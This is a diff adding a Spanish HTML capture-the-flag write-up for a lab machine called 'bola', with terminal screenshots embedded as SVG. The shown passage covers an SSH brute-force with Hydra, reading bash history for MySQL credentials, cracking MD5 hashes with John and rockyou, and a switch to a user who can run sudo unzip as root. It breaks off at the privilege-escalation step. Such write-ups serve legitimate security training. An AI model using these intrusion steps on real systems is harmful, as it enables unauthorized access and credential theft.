+                url("https://cdnjs.cloudflare.com/ajax/libs/firacode/6.2.0/woff2/FiraCode-Regular.woff2") format("woff2"),
+                url("https://cdnjs.cloudflare.com/ajax/libs/firacode/6.2.0/woff/FiraCode-Regular.woff") format("woff");
+        font-style: normal;
+        font-weight: 400;
+    }
+    @font-face {
+        font-family: "Fira Code";
+        src: local("FiraCode-Bold"),
+                url("https://cdnjs.cloudflare.com/ajax/libs/firacode/6.2.0/woff2/FiraCode-Bold.woff2") format("woff2"),
+                url("https://cdnjs.cloudflare.com/ajax/libs/firacode/6.2.0/woff/FiraCode-Bold.woff") format("woff");
+        font-style: bold;
+        font-weight: 700;
+    }
+
+    .terminal-581437796-matrix {
+        font-family: Fira Code, monospace;
+        font-size: 20px;
+        line-height: 24.4px;
+        font-variant-east-asian: full-width;
+    }
+
+    .terminal-581437796-title {
+        font-size: 18px;
+        font-weight: bold;
+        font-family: arial;
+    }
+
+    .terminal-581437796-r1 { fill: #cc555a }
+.terminal-581437796-r2 { fill: #268bd2;font-weight: bold }
+.terminal-581437796-r3 { fill: #2aa198 }
+.terminal-581437796-r4 { fill: #c5c8c6 }
+.terminal-581437796-r5 { fill: #eee8d5;font-weight: bold }
+.terminal-581437796-r6 { fill: #93a1a1 }
+.terminal-581437796-r7 { fill: #00ff87;font-weight: bold }
+.terminal-581437796-r8 { fill: #586e75 }
+.terminal-581437796-r9 { fill: #859900;font-weight: bold }
+    </style>
+
+    <defs>
+    <clipPath id="terminal-581437796-clip-terminal">
+      <rect x="0" y="0" width="1145.8" height="243.0" />
+    </clipPath>
+    <clipPath id="terminal-581437796-line-0">
+    <rect x="0" y="1.5" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-581437796-line-1">
+    <rect x="0" y="25.9" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-581437796-line-2">
+    <rect x="0" y="50.3" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-581437796-line-3">
+    <rect x="0" y="74.7" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-581437796-line-4">
+    <rect x="0" y="99.1" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-581437796-line-5">
+    <rect x="0" y="123.5" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-581437796-line-6">
+    <rect x="0" y="147.9" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-581437796-line-7">
+    <rect x="0" y="172.3" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-581437796-line-8">
+    <rect x="0" y="196.7" width="1146.8" height="24.65"/>
+            </clipPath>
+    </defs>
+
+    <rect fill="#292929" stroke="rgba(255,255,255,0.35)" stroke-width="1" x="1" y="1" width="1163" height="292" rx="8"/><text class="terminal-581437796-title" fill="#c5c8c6" text-anchor="middle" x="581" y="27">kali@kali:&#160;~&#160;—&#160;Acceso&#160;inicial&#160;(SSH)</text>
+            <g transform="translate(26,22)">
+            <circle cx="0" cy="0" r="7" fill="#ff5f57"/>
+            <circle cx="22" cy="0" r="7" fill="#febc2e"/>
+            <circle cx="44" cy="0" r="7" fill="#28c840"/>
+            </g>
+        
+    <g transform="translate(9, 41)" clip-path="url(#terminal-581437796-clip-terminal)">
+    
+    <g class="terminal-581437796-matrix">
+    <text class="terminal-581437796-r1" x="0" y="20" textLength="48.8" clip-path="url(#terminal-581437796-line-0)">┌──(</text><text class="terminal-581437796-r2" x="48.8" y="20" textLength="109.8" clip-path="url(#terminal-581437796-line-0)">kali㉿kali</text><text class="terminal-581437796-r1" x="170.8" y="20" textLength="36.6" clip-path="url(#terminal-581437796-line-0)">)-[</text><text class="terminal-581437796-r3" x="207.4" y="20" textLength="12.2" clip-path="url(#terminal-581437796-line-0)">~</text><text class="terminal-581437796-r1" x="219.6" y="20" textLength="12.2" clip-path="url(#terminal-581437796-line-0)">]</text><text class="terminal-581437796-r4" x="1146.8" y="20" textLength="12.2" clip-path="url(#terminal-581437796-line-0)">
+</text><text class="terminal-581437796-r1" x="0" y="44.4" textLength="24.4" clip-path="url(#terminal-581437796-line-1)">└─</text><text class="terminal-581437796-r2" x="24.4" y="44.4" textLength="12.2" clip-path="url(#terminal-581437796-line-1)">$</text><text class="terminal-581437796-r5" x="48.8" y="44.4" textLength="524.6" clip-path="url(#terminal-581437796-line-1)">hydra&#160;-L&#160;usuarios.txt&#160;-e&#160;s&#160;ssh://172.17.0.2</text><text class="terminal-581437796-r4" x="1146.8" y="44.4" textLength="12.2" clip-path="url(#terminal-581437796-line-1)">
+</text><text class="terminal-581437796-r6" x="0" y="68.8" textLength="268.4" clip-path="url(#terminal-581437796-line-2)">Hydra&#160;v9.5&#160;starting...</text><text class="terminal-581437796-r4" x="1146.8" y="68.8" textLength="12.2" clip-path="url(#terminal-581437796-line-2)">
+</text><text class="terminal-581437796-r7" x="0" y="93.2" textLength="48.8" clip-path="url(#terminal-581437796-line-3)">[22]</text><text class="terminal-581437796-r7" x="48.8" y="93.2" textLength="634.4" clip-path="url(#terminal-581437796-line-3)">&#160;host:&#160;172.17.0.2&#160;&#160;&#160;login:&#160;steven&#160;&#160;&#160;password:&#160;steven</text><text class="terminal-581437796-r4" x="1146.8" y="93.2" textLength="12.2" clip-path="url(#terminal-581437796-line-3)">
+</text><text class="terminal-581437796-r4" x="1146.8" y="117.6" textLength="12.2" clip-path="url(#terminal-581437796-line-4)">
+</text><text class="terminal-581437796-r1" x="0" y="142" textLength="48.8" clip-path="url(#terminal-581437796-line-5)">┌──(</text><text class="terminal-581437796-r2" x="48.8" y="142" textLength="109.8" clip-path="url(#terminal-581437796-line-5)">kali㉿kali</text><text class="terminal-581437796-r1" x="170.8" y="142" textLength="36.6" clip-path="url(#terminal-581437796-line-5)">)-[</text><text class="terminal-581437796-r3" x="207.4" y="142" textLength="12.2" clip-path="url(#terminal-581437796-line-5)">~</text><text class="terminal-581437796-r1" x="219.6" y="142" textLength="12.2" clip-path="url(#terminal-581437796-line-5)">]</text><text class="terminal-581437796-r4" x="1146.8" y="142" textLength="12.2" clip-path="url(#terminal-581437796-line-5)">
+</text><text class="terminal-581437796-r1" x="0" y="166.4" textLength="24.4" clip-path="url(#terminal-581437796-line-6)">└─</text><text class="terminal-581437796-r2" x="24.4" y="166.4" textLength="12.2" clip-path="url(#terminal-581437796-line-6)">$</text><text class="terminal-581437796-r5" x="48.8" y="166.4" textLength="256.2" clip-path="url(#terminal-581437796-line-6)">ssh&#160;steven@172.17.0.2</text><text class="terminal-581437796-r4" x="1146.8" y="166.4" textLength="12.2" clip-path="url(#terminal-581437796-line-6)">
+</text><text class="terminal-581437796-r6" x="0" y="190.8" textLength="366" clip-path="url(#terminal-581437796-line-7)">steven@172.17.0.2&#x27;s&#160;password:&#160;</text><text class="terminal-581437796-r8" x="366" y="190.8" textLength="97.6" clip-path="url(#terminal-581437796-line-7)">(steven)</text><text class="terminal-581437796-r4" x="1146.8" y="190.8" textLength="12.2" clip-path="url(#terminal-581437796-line-7)">
+</text><text class="terminal-581437796-r9" x="0" y="215.2" textLength="134.2" clip-path="url(#terminal-581437796-line-8)">steven@bola</text><text class="terminal-581437796-r4" x="134.2" y="215.2" textLength="12.2" clip-path="url(#terminal-581437796-line-8)">:</text><text class="terminal-581437796-r3" x="146.4" y="215.2" textLength="12.2" clip-path="url(#terminal-581437796-line-8)">~</text><text class="terminal-581437796-r4" x="158.6" y="215.2" textLength="24.4" clip-path="url(#terminal-581437796-line-8)">$&#160;</text><text class="terminal-581437796-r5" x="183" y="215.2" textLength="24.4" clip-path="url(#terminal-581437796-line-8)">id</text><text class="terminal-581437796-r4" x="1146.8" y="215.2" textLength="12.2" clip-path="url(#terminal-581437796-line-8)">
+</text><text class="terminal-581437796-r7" x="0" y="239.6" textLength="646.6" clip-path="url(#terminal-581437796-line-9)">uid=1000(steven)&#160;gid=1000(steven)&#160;groups=1000(steven)</text><text class="terminal-581437796-r4" x="1146.8" y="239.6" textLength="12.2" clip-path="url(#terminal-581437796-line-9)">
+</text>
+    </g>
+    </g>
+</svg></div>
+  <p class="cap"><b>steven:steven</b>. De los 20 usuarios filtrados por el BOLA, <code>steven</code> es el único que además existe en el sistema, y reutiliza su nombre como contraseña.</p>
+
+  <h2><span class="hash">04</span>Post-explotación — MySQL</h2>
+  <p>El historial de la shell de steven delata credenciales de MySQL. Dentro de la base de datos <code>secretito</code> hay una tabla de usuarios con contraseñas en MD5:</p>
+  <div class="shot"><svg style="width:100%;height:auto;display:block" class="rich-terminal" viewBox="0 0 1165 513.5999999999999" xmlns="http://www.w3.org/2000/svg">
+    <!-- Generated with Rich https://www.textualize.io -->
+    <style>
+
+    @font-face {
+        font-family: "Fira Code";
+        src: local("FiraCode-Regular"),
+                url("https://cdnjs.cloudflare.com/ajax/libs/firacode/6.2.0/woff2/FiraCode-Regular.woff2") format("woff2"),
+                url("https://cdnjs.cloudflare.com/ajax/libs/firacode/6.2.0/woff/FiraCode-Regular.woff") format("woff");
+        font-style: normal;
+        font-weight: 400;
+    }
+    @font-face {
+        font-family: "Fira Code";
+        src: local("FiraCode-Bold"),
+                url("https://cdnjs.cloudflare.com/ajax/libs/firacode/6.2.0/woff2/FiraCode-Bold.woff2") format("woff2"),
+                url("https://cdnjs.cloudflare.com/ajax/libs/firacode/6.2.0/woff/FiraCode-Bold.woff") format("woff");
+        font-style: bold;
+        font-weight: 700;
+    }
+
+    .terminal-493952582-matrix {
+        font-family: Fira Code, monospace;
+        font-size: 20px;
+        line-height: 24.4px;
+        font-variant-east-asian: full-width;
+    }
+
+    .terminal-493952582-title {
+        font-size: 18px;
+        font-weight: bold;
+        font-family: arial;
+    }
+
+    .terminal-493952582-r1 { fill: #859900;font-weight: bold }
+.terminal-493952582-r2 { fill: #c5c8c6 }
+.terminal-493952582-r3 { fill: #2aa198 }
+.terminal-493952582-r4 { fill: #eee8d5;font-weight: bold }
+.terminal-493952582-r5 { fill: #93a1a1 }
+.terminal-493952582-r6 { fill: #ff5f5f;font-weight: bold }
+.terminal-493952582-r7 { fill: #cc555a }
+.terminal-493952582-r8 { fill: #268bd2;font-weight: bold }
+.terminal-493952582-r9 { fill: #00ff87;font-weight: bold }
+    </style>
+
+    <defs>
+    <clipPath id="terminal-493952582-clip-terminal">
+      <rect x="0" y="0" width="1145.8" height="462.59999999999997" />
+    </clipPath>
+    <clipPath id="terminal-493952582-line-0">
+    <rect x="0" y="1.5" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-493952582-line-1">
+    <rect x="0" y="25.9" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-493952582-line-2">
+    <rect x="0" y="50.3" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-493952582-line-3">
+    <rect x="0" y="74.7" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-493952582-line-4">
+    <rect x="0" y="99.1" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-493952582-line-5">
+    <rect x="0" y="123.5" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-493952582-line-6">
+    <rect x="0" y="147.9" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-493952582-line-7">
+    <rect x="0" y="172.3" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-493952582-line-8">
+    <rect x="0" y="196.7" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-493952582-line-9">
+    <rect x="0" y="221.1" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-493952582-line-10">
+    <rect x="0" y="245.5" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-493952582-line-11">
+    <rect x="0" y="269.9" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-493952582-line-12">
+    <rect x="0" y="294.3" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-493952582-line-13">
+    <rect x="0" y="318.7" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-493952582-line-14">
+    <rect x="0" y="343.1" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-493952582-line-15">
+    <rect x="0" y="367.5" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-493952582-line-16">
+    <rect x="0" y="391.9" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-493952582-line-17">
+    <rect x="0" y="416.3" width="1146.8" height="24.65"/>
+            </clipPath>
+    </defs>
+
+    <rect fill="#292929" stroke="rgba(255,255,255,0.35)" stroke-width="1" x="1" y="1" width="1163" height="511.6" rx="8"/><text class="terminal-493952582-title" fill="#c5c8c6" text-anchor="middle" x="581" y="27">steven@bola:&#160;~&#160;—&#160;Saqueo&#160;de&#160;MySQL</text>
+            <g transform="translate(26,22)">
+            <circle cx="0" cy="0" r="7" fill="#ff5f57"/>
+            <circle cx="22" cy="0" r="7" fill="#febc2e"/>
+            <circle cx="44" cy="0" r="7" fill="#28c840"/>
+            </g>
+        
+    <g transform="translate(9, 41)" clip-path="url(#terminal-493952582-clip-terminal)">
+    
+    <g class="terminal-493952582-matrix">
+    <text class="terminal-493952582-r1" x="0" y="20" textLength="134.2" clip-path="url(#terminal-493952582-line-0)">steven@bola</text><text class="terminal-493952582-r2" x="134.2" y="20" textLength="12.2" clip-path="url(#terminal-493952582-line-0)">:</text><text class="terminal-493952582-r3" x="146.4" y="20" textLength="12.2" clip-path="url(#terminal-493952582-line-0)">~</text><text class="terminal-493952582-r2" x="158.6" y="20" textLength="24.4" clip-path="url(#terminal-493952582-line-0)">$&#160;</text><text class="terminal-493952582-r4" x="183" y="20" textLength="231.8" clip-path="url(#terminal-493952582-line-0)">cat&#160;~/.bash_history</text><text class="terminal-493952582-r2" x="1146.8" y="20" textLength="12.2" clip-path="url(#terminal-493952582-line-0)">
+</text><text class="terminal-493952582-r5" x="0" y="44.4" textLength="292.8" clip-path="url(#terminal-493952582-line-1)">mysql&#160;-u&#160;steven&#160;-psteven</text><text class="terminal-493952582-r2" x="1146.8" y="44.4" textLength="12.2" clip-path="url(#terminal-493952582-line-1)">
+</text><text class="terminal-493952582-r5" x="0" y="68.8" textLength="85.4" clip-path="url(#terminal-493952582-line-2)">sudo&#160;-l</text><text class="terminal-493952582-r2" x="1146.8" y="68.8" textLength="12.2" clip-path="url(#terminal-493952582-line-2)">
+</text><text class="terminal-493952582-r2" x="1146.8" y="93.2" textLength="12.2" clip-path="url(#terminal-493952582-line-3)">
+</text><text class="terminal-493952582-r1" x="0" y="117.6" textLength="134.2" clip-path="url(#terminal-493952582-line-4)">steven@bola</text><text class="terminal-493952582-r2" x="134.2" y="117.6" textLength="12.2" clip-path="url(#terminal-493952582-line-4)">:</text><text class="terminal-493952582-r3" x="146.4" y="117.6" textLength="12.2" clip-path="url(#terminal-493952582-line-4)">~</text><text class="terminal-493952582-r2" x="158.6" y="117.6" textLength="24.4" clip-path="url(#terminal-493952582-line-4)">$&#160;</text><text class="terminal-493952582-r4" x="183" y="117.6" textLength="292.8" clip-path="url(#terminal-493952582-line-4)">mysql&#160;-u&#160;steven&#160;-psteven</text><text class="terminal-493952582-r2" x="1146.8" y="117.6" textLength="12.2" clip-path="url(#terminal-493952582-line-4)">
+</text><text class="terminal-493952582-r5" x="0" y="142" textLength="695.4" clip-path="url(#terminal-493952582-line-5)">MariaDB&#160;[(none)]&gt;&#160;use&#160;secretito;&#160;&#160;select&#160;*&#160;from&#160;usuarios;</text><text class="terminal-493952582-r2" x="1146.8" y="142" textLength="12.2" clip-path="url(#terminal-493952582-line-5)">
+</text><text class="terminal-493952582-r5" x="0" y="166.4" textLength="646.6" clip-path="url(#terminal-493952582-line-6)">+----+-----------+----------------------------------+</text><text class="terminal-493952582-r2" x="1146.8" y="166.4" textLength="12.2" clip-path="url(#terminal-493952582-line-6)">
+</text><text class="terminal-493952582-r5" x="0" y="190.8" textLength="646.6" clip-path="url(#terminal-493952582-line-7)">|&#160;id&#160;|&#160;usuario&#160;&#160;&#160;|&#160;password&#160;(MD5)&#160;&#160;&#160;&#160;&#160;&#160;&#160;&#160;&#160;&#160;&#160;&#160;&#160;&#160;&#160;&#160;&#160;&#160;&#160;|</text><text class="terminal-493952582-r2" x="1146.8" y="190.8" textLength="12.2" clip-path="url(#terminal-493952582-line-7)">
+</text><text class="terminal-493952582-r5" x="0" y="215.2" textLength="646.6" clip-path="url(#terminal-493952582-line-8)">+----+-----------+----------------------------------+</text><text class="terminal-493952582-r2" x="1146.8" y="215.2" textLength="12.2" clip-path="url(#terminal-493952582-line-8)">
+</text><text class="terminal-493952582-r5" x="0" y="239.6" textLength="646.6" clip-path="url(#terminal-493952582-line-9)">|&#160;&#160;1&#160;|&#160;alice&#160;&#160;&#160;&#160;&#160;|&#160;8bdffaa69d328c1d4ae3aeadc97de223&#160;|</text><text class="terminal-493952582-r2" x="1146.8" y="239.6" textLength="12.2" clip-path="url(#terminal-493952582-line-9)">
+</text><text class="terminal-493952582-r5" x="0" y="264" textLength="646.6" clip-path="url(#terminal-493952582-line-10)">|&#160;&#160;2&#160;|&#160;bob&#160;&#160;&#160;&#160;&#160;&#160;&#160;|&#160;d8578edf8458ce06fbc5bb76a58c5ca4&#160;|</text><text class="terminal-493952582-r2" x="1146.8" y="264" textLength="12.2" clip-path="url(#terminal-493952582-line-10)">
+</text><text class="terminal-493952582-r5" x="0" y="288.4" textLength="646.6" clip-path="url(#terminal-493952582-line-11)">|&#160;&#160;3&#160;|&#160;charlie&#160;&#160;&#160;|&#160;e99a18c428cb38d5f260853678922e03&#160;|</text><text class="terminal-493952582-r2" x="1146.8" y="288.4" textLength="12.2" clip-path="url(#terminal-493952582-line-11)">
+</text><text class="terminal-493952582-r6" x="0" y="312.8" textLength="646.6" clip-path="url(#terminal-493952582-line-12)">|&#160;&#160;4&#160;|&#160;baluadmin&#160;|&#160;aa87ddc5b4c24406d26ddad771ef44b0&#160;|</text><text class="terminal-493952582-r2" x="1146.8" y="312.8" textLength="12.2" clip-path="url(#terminal-493952582-line-12)">
+</text><text class="terminal-493952582-r5" x="0" y="337.2" textLength="646.6" clip-path="url(#terminal-493952582-line-13)">|&#160;&#160;5&#160;|&#160;diana&#160;&#160;&#160;&#160;&#160;|&#160;e10adc3949ba59abbe56e057f20f883e&#160;|</text><text class="terminal-493952582-r2" x="1146.8" y="337.2" textLength="12.2" clip-path="url(#terminal-493952582-line-13)">
+</text><text class="terminal-493952582-r5" x="0" y="361.6" textLength="646.6" clip-path="url(#terminal-493952582-line-14)">+----+-----------+----------------------------------+</text><text class="terminal-493952582-r2" x="1146.8" y="361.6" textLength="12.2" clip-path="url(#terminal-493952582-line-14)">
+</text><text class="terminal-493952582-r2" x="1146.8" y="386" textLength="12.2" clip-path="url(#terminal-493952582-line-15)">
+</text><text class="terminal-493952582-r7" x="0" y="410.4" textLength="48.8" clip-path="url(#terminal-493952582-line-16)">┌──(</text><text class="terminal-493952582-r8" x="48.8" y="410.4" textLength="109.8" clip-path="url(#terminal-493952582-line-16)">kali㉿kali</text><text class="terminal-493952582-r7" x="170.8" y="410.4" textLength="36.6" clip-path="url(#terminal-493952582-line-16)">)-[</text><text class="terminal-493952582-r3" x="207.4" y="410.4" textLength="12.2" clip-path="url(#terminal-493952582-line-16)">~</text><text class="terminal-493952582-r7" x="219.6" y="410.4" textLength="12.2" clip-path="url(#terminal-493952582-line-16)">]</text><text class="terminal-493952582-r2" x="1146.8" y="410.4" textLength="12.2" clip-path="url(#terminal-493952582-line-16)">
+</text><text class="terminal-493952582-r7" x="0" y="434.8" textLength="24.4" clip-path="url(#terminal-493952582-line-17)">└─</text><text class="terminal-493952582-r8" x="24.4" y="434.8" textLength="12.2" clip-path="url(#terminal-493952582-line-17)">$</text><text class="terminal-493952582-r4" x="48.8" y="434.8" textLength="646.6" clip-path="url(#terminal-493952582-line-17)">john&#160;--format=raw-md5&#160;--wordlist=rockyou.txt&#160;hash.txt</text><text class="terminal-493952582-r2" x="1146.8" y="434.8" textLength="12.2" clip-path="url(#terminal-493952582-line-17)">
+</text><text class="terminal-493952582-r9" x="0" y="459.2" textLength="341.6" clip-path="url(#terminal-493952582-line-18)">estrella&#160;&#160;&#160;&#160;&#160;&#160;&#160;&#160;&#160;(baluadmin)</text><text class="terminal-493952582-r2" x="1146.8" y="459.2" textLength="12.2" clip-path="url(#terminal-493952582-line-18)">
+</text>
+    </g>
+    </g>
+</svg></div>
+  <p class="cap">Aparece <b>baluadmin</b>, que no estaba en la API pero sí es usuario del sistema. Su hash MD5 <code>aa87ddc5…</code> cae al instante contra <em>rockyou</em>: <b>estrella</b>.</p>
+
+  <h2><span class="hash">05</span>Movimiento lateral — baluadmin</h2>
+  <p>La contraseña de la base de datos coincide con la del usuario del sistema. Reviso de inmediato sus permisos de <code>sudo</code>:</p>
+  <div class="shot"><svg style="width:100%;height:auto;display:block" class="rich-terminal" viewBox="0 0 1165 245.2" xmlns="http://www.w3.org/2000/svg">
+    <!-- Generated with Rich https://www.textualize.io -->
+    <style>
+
+    @font-face {
+        font-family: "Fira Code";
+        src: local("FiraCode-Regular"),
+                url("https://cdnjs.cloudflare.com/ajax/libs/firacode/6.2.0/woff2/FiraCode-Regular.woff2") format("woff2"),
+                url("https://cdnjs.cloudflare.com/ajax/libs/firacode/6.2.0/woff/FiraCode-Regular.woff") format("woff");
+        font-style: normal;
+        font-weight: 400;
+    }
+    @font-face {
+        font-family: "Fira Code";
+        src: local("FiraCode-Bold"),
+                url("https://cdnjs.cloudflare.com/ajax/libs/firacode/6.2.0/woff2/FiraCode-Bold.woff2") format("woff2"),
+                url("https://cdnjs.cloudflare.com/ajax/libs/firacode/6.2.0/woff/FiraCode-Bold.woff") format("woff");
+        font-style: bold;
+        font-weight: 700;
+    }
+
+    .terminal-2457388374-matrix {
+        font-family: Fira Code, monospace;
+        font-size: 20px;
+        line-height: 24.4px;
+        font-variant-east-asian: full-width;
+    }
+
+    .terminal-2457388374-title {
+        font-size: 18px;
+        font-weight: bold;
+        font-family: arial;
+    }
+
+    .terminal-2457388374-r1 { fill: #859900;font-weight: bold }
+.terminal-2457388374-r2 { fill: #c5c8c6 }
+.terminal-2457388374-r3 { fill: #2aa198 }
+.terminal-2457388374-r4 { fill: #eee8d5;font-weight: bold }
+.terminal-2457388374-r5 { fill: #93a1a1 }
+.terminal-2457388374-r6 { fill: #586e75 }
+.terminal-2457388374-r7 { fill: #ff5f5f;font-weight: bold }
+    </style>
+
+    <defs>
+    <clipPath id="terminal-2457388374-clip-terminal">
+      <rect x="0" y="0" width="1145.8" height="194.2" />
+    </clipPath>
+    <clipPath id="terminal-2457388374-line-0">
+    <rect x="0" y="1.5" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-2457388374-line-1">
+    <rect x="0" y="25.9" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-2457388374-line-2">
+    <rect x="0" y="50.3" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-2457388374-line-3">
+    <rect x="0" y="74.7" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-2457388374-line-4">
+    <rect x="0" y="99.1" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-2457388374-line-5">
+    <rect x="0" y="123.5" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-2457388374-line-6">
+    <rect x="0" y="147.9" width="1146.8" height="24.65"/>
+            </clipPath>
+    </defs>
+
+    <rect fill="#292929" stroke="rgba(255,255,255,0.35)" stroke-width="1" x="1" y="1" width="1163" height="243.2" rx="8"/><text class="terminal-2457388374-title" fill="#c5c8c6" text-anchor="middle" x="581" y="27">baluadmin@bola:&#160;~&#160;—&#160;Movimiento&#160;lateral</text>
+            <g transform="translate(26,22)">
+            <circle cx="0" cy="0" r="7" fill="#ff5f57"/>
+            <circle cx="22" cy="0" r="7" fill="#febc2e"/>
+            <circle cx="44" cy="0" r="7" fill="#28c840"/>
+            </g>
+        
+    <g transform="translate(9, 41)" clip-path="url(#terminal-2457388374-clip-terminal)">
+    
+    <g class="terminal-2457388374-matrix">
+    <text class="terminal-2457388374-r1" x="0" y="20" textLength="134.2" clip-path="url(#terminal-2457388374-line-0)">steven@bola</text><text class="terminal-2457388374-r2" x="134.2" y="20" textLength="12.2" clip-path="url(#terminal-2457388374-line-0)">:</text><text class="terminal-2457388374-r3" x="146.4" y="20" textLength="12.2" clip-path="url(#terminal-2457388374-line-0)">~</text><text class="terminal-2457388374-r2" x="158.6" y="20" textLength="24.4" clip-path="url(#terminal-2457388374-line-0)">$&#160;</text><text class="terminal-2457388374-r4" x="183" y="20" textLength="146.4" clip-path="url(#terminal-2457388374-line-0)">su&#160;baluadmin</text><text class="terminal-2457388374-r2" x="1146.8" y="20" textLength="12.2" clip-path="url(#terminal-2457388374-line-0)">
+</text><text class="terminal-2457388374-r5" x="0" y="44.4" textLength="122" clip-path="url(#terminal-2457388374-line-1)">Password:&#160;</text><text class="terminal-2457388374-r6" x="122" y="44.4" textLength="122" clip-path="url(#terminal-2457388374-line-1)">(estrella)</text><text class="terminal-2457388374-r2" x="1146.8" y="44.4" textLength="12.2" clip-path="url(#terminal-2457388374-line-1)">
+</text><text class="terminal-2457388374-r1" x="0" y="68.8" textLength="170.8" clip-path="url(#terminal-2457388374-line-2)">baluadmin@bola</text><text class="terminal-2457388374-r2" x="170.8" y="68.8" textLength="12.2" clip-path="url(#terminal-2457388374-line-2)">:</text><text class="terminal-2457388374-r3" x="183" y="68.8" textLength="12.2" clip-path="url(#terminal-2457388374-line-2)">~</text><text class="terminal-2457388374-r2" x="195.2" y="68.8" textLength="24.4" clip-path="url(#terminal-2457388374-line-2)">$&#160;</text><text class="terminal-2457388374-r4" x="219.6" y="68.8" textLength="24.4" clip-path="url(#terminal-2457388374-line-2)">id</text><text class="terminal-2457388374-r2" x="1146.8" y="68.8" textLength="12.2" clip-path="url(#terminal-2457388374-line-2)">
+</text><text class="terminal-2457388374-r5" x="0" y="93.2" textLength="756.4" clip-path="url(#terminal-2457388374-line-3)">uid=1001(baluadmin)&#160;gid=1001(baluadmin)&#160;groups=1001(baluadmin)</text><text class="terminal-2457388374-r2" x="1146.8" y="93.2" textLength="12.2" clip-path="url(#terminal-2457388374-line-3)">
+</text><text class="terminal-2457388374-r2" x="1146.8" y="117.6" textLength="12.2" clip-path="url(#terminal-2457388374-line-4)">
+</text><text class="terminal-2457388374-r1" x="0" y="142" textLength="170.8" clip-path="url(#terminal-2457388374-line-5)">baluadmin@bola</text><text class="terminal-2457388374-r2" x="170.8" y="142" textLength="12.2" clip-path="url(#terminal-2457388374-line-5)">:</text><text class="terminal-2457388374-r3" x="183" y="142" textLength="12.2" clip-path="url(#terminal-2457388374-line-5)">~</text><text class="terminal-2457388374-r2" x="195.2" y="142" textLength="24.4" clip-path="url(#terminal-2457388374-line-5)">$&#160;</text><text class="terminal-2457388374-r4" x="219.6" y="142" textLength="85.4" clip-path="url(#terminal-2457388374-line-5)">sudo&#160;-l</text><text class="terminal-2457388374-r2" x="1146.8" y="142" textLength="12.2" clip-path="url(#terminal-2457388374-line-5)">
+</text><text class="terminal-2457388374-r5" x="0" y="166.4" textLength="658.8" clip-path="url(#terminal-2457388374-line-6)">User&#160;baluadmin&#160;may&#160;run&#160;the&#160;following&#160;commands&#160;on&#160;bola:</text><text class="terminal-2457388374-r2" x="1146.8" y="166.4" textLength="12.2" clip-path="url(#terminal-2457388374-line-6)">
+</text><text class="terminal-2457388374-r7" x="0" y="190.8" textLength="414.8" clip-path="url(#terminal-2457388374-line-7)">&#160;&#160;&#160;&#160;(ALL)&#160;NOPASSWD:&#160;/usr/bin/unzip</text><text class="terminal-2457388374-r2" x="1146.8" y="190.8" textLength="12.2" clip-path="url(#terminal-2457388374-line-7)">
+</text>
+    </g>
+    </g>
+</svg></div>
+  <p class="cap"><code>baluadmin</code> puede ejecutar <b>unzip como root sin contraseña</b>. Esa es la puerta a la escalada.</p>
+
+  <h2><span class="hash">06</span>Escalada de privilegios — root</h2>
+  <p>Busco archivos <code>.zip</code> por el sistema. Hay uno que pertenece a root y no puedo leer… pero sí descomprimir con <code>sudo unzip</code>, que corre como root:</p>
+  <div class="shot"><svg style="width:100%;height:auto;display:block" class="rich-terminal" viewBox="0 0 1165 367.2" xmlns="http://www.w3.org/2000/svg">
+    <!-- Generated with Rich https://www.textualize.io -->
+    <style>
+
+    @font-face {
+        font-family: "Fira Code";
+        src: local("FiraCode-Regular"),
+                url("https://cdnjs.cloudflare.com/ajax/libs/firacode/6.2.0/woff2/FiraCode-Regular.woff2") format("woff2"),
+                url("https://cdnjs.cloudflare.com/ajax/libs/firacode/6.2.0/woff/FiraCode-Regular.woff") format("woff");
+        font-style: normal;
+        font-weight: 400;
+    }
+    @font-face {
+        font-family: "Fira Code";
+        src: local("FiraCode-Bold"),
+                url("https://cdnjs.cloudflare.com/ajax/libs/firacode/6.2.0/woff2/FiraCode-Bold.woff2") format("woff2"),
+                url("https://cdnjs.cloudflare.com/ajax/libs/firacode/6.2.0/woff/FiraCode-Bold.woff") format("woff");
+        font-style: bold;
+        font-weight: 700;
+    }
+
+    .terminal-3460290360-matrix {
+        font-family: Fira Code, monospace;
+        font-size: 20px;
+        line-height: 24.4px;
+        font-variant-east-asian: full-width;
+    }
+
+    .terminal-3460290360-title {
+        font-size: 18px;
+        font-weight: bold;
+        font-family: arial;
+    }
+
+    .terminal-3460290360-r1 { fill: #859900;font-weight: bold }
+.terminal-3460290360-r2 { fill: #c5c8c6 }
